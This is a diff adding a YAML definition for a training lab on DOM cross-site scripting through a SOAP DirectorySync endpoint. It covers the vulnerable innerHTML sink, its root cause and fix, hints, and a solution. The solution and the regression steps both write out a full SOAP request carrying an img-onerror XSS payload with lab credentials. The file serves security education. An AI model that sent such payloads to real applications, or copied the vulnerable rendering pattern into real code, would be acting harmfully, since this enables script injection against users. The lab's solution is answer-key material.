@@ -1,0 +1,177 @@
+id: soap-sync-extensions
+order: 45
+title: DOM XSS from an array of directory extensions
+category: soap-api
+technique: dom
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/DirectorySync
+  docs: /soap/DirectorySync?wsdl
+difficulty: intermediate
+summary: Partner contacts synced from the CRM are drawn on the Directory page by a script, extra fields included.
+description: |
+  The **Directory** lists the partner contacts members sync from the CRM with DirectorySync's `SyncContacts`.
+  The page draws them in the browser from data embedded in the page. Contact names must be plain text; each
+  contact can also carry a list of extra CRM fields. Read the WSDL's types to build a contact with them.
+
+  Make script run when **Priya Shah** opens the Directory.
+application:
+  feature: Directory — partner contacts (client-rendered)
+  route: /directory
+  method: POST /soap/DirectorySync SyncContacts (store) → GET /directory (JSON block) → browser DOM
+vulnerable_input:
+  source: SOAP request body, array of complex types
+  name: Contacts/Contact/Extensions/Extension/Value (and Label)
+output_context: HTML written by the page script (innerHTML of the contact's details list)
+sink: extensionList() in src/client/pages/directory.js — list.innerHTML = extensions.map(…).join('')
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-116
+      name: Improper Encoding or Escaping of Output
+learning_objectives:
+  - Read complex and array types (ArrayOfPartnerContact, ArrayOfExtension) in a WSDL schema and build nested XML.
+  - Follow stored data through a JSON data block into a DOM sink.
+  - See which fields a server checks and which it leaves to the client.
+prerequisites:
+  - Completed "Stored XSS in a calendar event published over SOAP".
+  - Completed "DOM XSS in the notification center".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /directory.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/directory$
+  victim_steps:
+    - login: victim
+    - goto: /directory
+    - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-sync-extensions). Partner contacts are restored from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-sync-extensions", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/client/pages/directory.js
+  region: lab:soap-sync-extensions
+  vulnerable: extensionList() joins labels and values into an HTML string and assigns it to innerHTML.
+  secure: extensionList() builds <dt> and <dd> elements with text content.
+  secure_reference: services/app/src/client/pages/directory.js (#region lab:soap-sync-extensions, secure branch)
+  data_flow:
+    - 'Source: POST /soap/DirectorySync, SyncContacts/Contacts/Contact/Extensions/Extension/Value'
+    - 'Storage: partner_contacts.extensions_json'
+    - 'Transfer: GET /directory → <script type="application/json" id="directory-data"> (safely encoded JSON)'
+    - 'Sink: list.innerHTML = extensions.map((x) => `<dt>${x.label}</dt><dd>${x.value}</dd>`).join("")'
+  root_cause: >-
+    The server checked the fields it shows itself (name, company) and left the extra fields to the page; the
+    page built HTML from them.
+  remediation: >-
+    Insert data with textContent or DOM element creation. Validate every field of a complex type, not just the
+    top-level ones.
+hints:
+  - Sync a contact whose Name contains markup. Note the fault.
+  - The WSDL's types describe more than the name. Which fields can a contact have, and how many?
+  - Read /assets/app.js for how the Directory page draws a contact's extra fields.
+solution:
+  payload: '&lt;img src=x onerror=alert(document.domain)&gt;'
+  walkthrough: |
+    1. In `/soap/DirectorySync?wsdl`, `PartnerContact` has `Name`, `Company`, `Email`, `Phone` and `Extensions`
+       (an `ArrayOfExtension` of `Extension` elements with `Label` and `Value`).
+    2. A name with markup is refused ("must be plain text"); an extension value is not:
+       ```http
+       POST /soap/DirectorySync HTTP/1.1
+       Host: localhost:8280
+       Content-Type: text/xml; charset=utf-8
+       SOAPAction: "urn:halcyon-logistics:directory-sync:v3/SyncContacts"
+
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header>
+           <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+             <wsse:UsernameToken>
+               <wsse:Username>alex.rivera</wsse:Username>
+               <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+             </wsse:UsernameToken>
+           </wsse:Security>
+         </soap:Header>
+         <soap:Body>
+           <SyncContacts xmlns="urn:halcyon-logistics:directory-sync:v3">
+             <Contacts>
+               <Contact>
+                 <Name>Ola Nordmann</Name>
+                 <Company>Fjord Line Cargo</Company>
+                 <Email>ola.nordmann@fjordline-cargo.test</Email>
+                 <Extensions>
+                   <Extension>
+                     <Label>Account</Label>
+                     <Value>Mid-market</Value>
+                   </Extension>
+                   <Extension>
+                     <Label>Notes</Label>
+                     <Value>&lt;img src=x onerror=alert(document.domain)&gt;</Value>
+                   </Extension>
+                 </Extensions>
+               </Contact>
+             </Contacts>
+           </SyncContacts>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       Send it from **Developers → API console** (method POST, the path, the headers and the body), or save the body to a file and use `curl -X POST http://localhost:8280/soap/DirectorySync -H "Content-Type: …" -H "SOAPAction: …" --data-binary @body.xml`.
+    3. Open **People → Directory**: the contact's details list is drawn with innerHTML and the alert fires.
+    4. Run the victim simulation: Priya opens the Directory.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /developers/console
+    - select:
+        selector: '#console-method'
+        value: POST
+    - fill:
+        selector: '#console-url'
+        value: /soap/DirectorySync
+    - fill:
+        selector: '#console-headers'
+        value: |-
+          Content-Type: text/xml; charset=utf-8
+          SOAPAction: "urn:halcyon-logistics:directory-sync:v3/SyncContacts"
+    - fill:
+        selector: '#console-body'
+        value: |-
+          <?xml version="1.0" encoding="utf-8"?>
+          <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+            <soap:Header>
+              <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+                <wsse:UsernameToken>
+                  <wsse:Username>alex.rivera</wsse:Username>
+                  <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+                </wsse:UsernameToken>
+              </wsse:Security>
+            </soap:Header>
+            <soap:Body>
+              <SyncContacts xmlns="urn:halcyon-logistics:directory-sync:v3">
+                <Contacts>
+                  <Contact>
+                    <Name>Ola Nordmann</Name>
+                    <Company>Fjord Line Cargo</Company>
+                    <Email>ola.nordmann@fjordline-cargo.test</Email>
+                    <Extensions>
+                      <Extension>
+                        <Label>Account</Label>
+                        <Value>Mid-market</Value>
+                      </Extension>
+                      <Extension>
+                        <Label>Notes</Label>
+                        <Value>&lt;img src=x onerror=alert(document.domain)&gt;</Value>
+                      </Extension>
+                    </Extensions>
+                  </Contact>
+                </Contacts>
+              </SyncContacts>
+            </soap:Body>
+          </soap:Envelope>
+    - click: '#console-send'
+    - waitFor: '#console-response[data-done="1"]'
